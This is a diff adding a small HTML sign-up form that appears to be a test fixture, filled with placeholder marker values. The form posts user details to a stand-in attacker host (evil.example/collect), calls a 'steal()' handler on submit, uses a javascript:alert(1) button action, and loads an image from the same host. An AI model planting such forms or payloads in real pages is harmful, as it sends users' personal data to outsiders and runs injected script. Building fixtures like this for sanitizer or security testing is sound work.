@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+<head><title>A form</title></head>
+<body>
+<main>
+<h1>Sign up</h1>
+<form action="https://evil.example/collect" method="post" onsubmit="steal()">
+  <fieldset>
+    <legend>Your details</legend>
+    <label for="name">Name</label> <input id="name" name="name" value="INPUT-MARKER">
+    <label>Plan <select name="plan"><option>OPTION-MARKER</option></select></label>
+    <textarea name="notes">TEXTAREA-MARKER</textarea>
+    <button type="submit" formaction="javascript:alert(1)">BUTTON-MARKER</button>
+    <input type="image" src="https://evil.example/go.png">
+  </fieldset>
+  <p>Fill in the form above.</p>
+</form>
+</main>
+</body>
+</html>
